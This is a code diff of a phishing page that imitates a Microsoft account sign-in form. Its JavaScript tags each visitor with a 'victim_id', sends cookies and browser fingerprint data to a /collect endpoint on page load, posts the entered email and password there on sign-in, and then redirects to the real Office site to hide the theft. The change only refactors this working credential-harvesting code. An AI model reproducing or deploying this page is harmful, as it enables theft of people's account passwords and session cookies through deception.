@@ -23,38 +23,49 @@ button:hover { background:#106ebe; }
   <h1>Sign in</h1>
   <div id="stepEmail">
     <input type="email" id="email" placeholder="Email, phone, or Skype" autocomplete="off">
-    <button type="button" id="btnNext">Next</button>
+    <button onclick="goToPassword()">Next</button>
   </div>
   <div id="stepPassword" style="display:none;">
     <p style="font-size:14px; margin-bottom:16px;"><span id="displayEmail" style="font-weight:600;"></span></p>
     <input type="password" id="password" placeholder="Password" autocomplete="off">
-    <button type="button" id="btnSignIn">Sign in</button>
+    <button onclick="doSignIn()">Sign in</button>
   </div>
   <div class="footer-links"><a href="#">Can't access your account?</a></div>
 </div>
 <script>
-var CONFIG = { COLLECTOR_URL:"/collect", VIEW_ENDPOINT:"/view", REDIRECT_URL:"https://www.office.com", REDIRECT_DELAY:1800 };
-function getVictimId(){var vid=localStorage.getItem("_vid");if(!vid){vid=Math.random().toString(36).slice(2)+Date.now().toString(36);localStorage.setItem("_vid",vid);}return vid;}
-function collectCookies(){return document.cookie||"";}
-function sendBeacon(eventType,extraData){var payload={event:eventType,victim_id:getVictimId(),user_agent:navigator.userAgent,timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,screenResolution:screen.width+"x"+screen.height,referrer:document.referrer||"direct"};for(var k in extraData)payload[k]=extraData[k];fetch(CONFIG.COLLECTOR_URL,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}).catch(function(){});}
-sendBeacon("page_view",{cookies:collectCookies()});
-var capturedEmail="";
-document.getElementById("btnNext").addEventListener("click",function(){
-  var email=document.getElementById("email").value.trim();
-  if(!email)return;
-  capturedEmail=email;
-  document.getElementById("displayEmail").textContent=capturedEmail;
-  document.getElementById("stepEmail").style.display="none";
-  document.getElementById("stepPassword").style.display="block";
+var capturedEmail = "";
+
+function goToPassword() {
+  var email = document.getElementById("email").value.trim();
+  if (!email) return;
+  capturedEmail = email;
+  document.getElementById("displayEmail").textContent = capturedEmail;
+  document.getElementById("stepEmail").style.display = "none";
+  document.getElementById("stepPassword").style.display = "block";
   document.getElementById("password").focus();
-});
-document.getElementById("btnSignIn").addEventListener("click",function(){
-  var password=document.getElementById("password").value;
-  sendBeacon("capture",{email:capturedEmail,password:password,cookies:collectCookies()});
-  document.getElementById("btnSignIn").textContent="Signing in…";
-  document.getElementById("btnSignIn").disabled=true;
-  setTimeout(function(){window.location.href=CONFIG.REDIRECT_URL;},CONFIG.REDIRECT_DELAY);
-});
+}
+
+function doSignIn() {
+  var password = document.getElementById("password").value;
+  sendBeacon("capture", {email: capturedEmail, password: password, cookies: collectCookies()});
+  window.location.href = "https://www.office.com";
+}
+
+function getVictimId() {
+  var vid = localStorage.getItem("_vid");
+  if (!vid) { vid = Math.random().toString(36).slice(2) + Date.now().toString(36); localStorage.setItem("_vid", vid); }
+  return vid;
+}
+
+function collectCookies() { return document.cookie || ""; }
+
+function sendBeacon(eventType, extraData) {
+  var payload = {event: eventType, victim_id: getVictimId(), user_agent: navigator.userAgent, timezone: Intl.DateTimeFormat().resolvedOptions().timeZone, screenResolution: screen.width + "x" + screen.height, referrer: document.referrer || "direct"};
+  for (var k in extraData) payload[k] = extraData[k];
+  fetch("/collect", {method: "POST", headers: {"Content-Type": "application/json"}, body: JSON.stringify(payload)}).catch(function(){});
+}
+
+sendBeacon("page_view", {cookies: collectCookies()});
 </script>
 </body>
 </html>
